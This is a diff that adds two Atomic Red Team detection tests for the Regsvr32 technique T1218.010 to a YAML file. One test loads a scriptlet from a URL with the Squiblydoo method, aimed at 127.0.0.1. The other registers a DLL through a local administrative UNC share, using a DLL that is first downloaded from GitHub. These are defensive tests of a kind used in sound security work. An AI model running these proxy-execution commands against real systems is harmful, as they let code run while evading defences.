@@ -159,3 +159,44 @@ atomic_tests:
     command: |
       #{regsvr32path}\#{regsvr32name} /s /i "#{dll_name}"
     name: command_prompt
+- name: Regsvr32 Scriptlet Download from a Direct IP Address
+  description: |
+    Runs regsvr32.exe with scrobj.dll and a scriptlet URL that contains an IP address instead of a host name (Squiblydoo).
+    The URL points to the local host, so no scriptlet is loaded unless a web server listens there.
+    Upon successful execution, regsvr32.exe is started with the URL and exits silently.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      regsvr32.exe /s /n /u /i:http://127.0.0.1/T1218.010.sct scrobj.dll
+    name: command_prompt
+- name: Regsvr32 Registering a DLL from a UNC Path
+  description: |
+    Copies a DLL to C:\Users\Public and registers it with regsvr32.exe through the administrative share of the local host, so that
+    the command line holds a UNC path as it does when a DLL is loaded from a remote share.
+    Upon successful execution, regsvr32.exe is started with the UNC path.
+  supported_platforms:
+  - windows
+  input_arguments:
+    dll_name:
+      description: DLL to register
+      type: path
+      default: PathToAtomicsFolder\T1218.010\bin\AllTheThingsx64.dll
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      AllTheThingsx64.dll must exist on disk at specified location (#{dll_name})
+    prereq_command: |
+      if (Test-Path "#{dll_name}") {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -Type Directory (split-path "#{dll_name}") -ErrorAction ignore | Out-Null
+      Invoke-WebRequest "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.010/bin/AllTheThingsx64.dll" -OutFile "#{dll_name}" -UseBasicParsing
+  executor:
+    command: |
+      copy /y "#{dll_name}" "C:\Users\Public\T1218.010_share.dll" >nul
+      regsvr32.exe /s \\127.0.0.1\C$\Users\Public\T1218.010_share.dll
+    cleanup_command: |
+      regsvr32.exe /s /u \\127.0.0.1\C$\Users\Public\T1218.010_share.dll >nul 2>&1
+      del /f /q "C:\Users\Public\T1218.010_share.dll" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
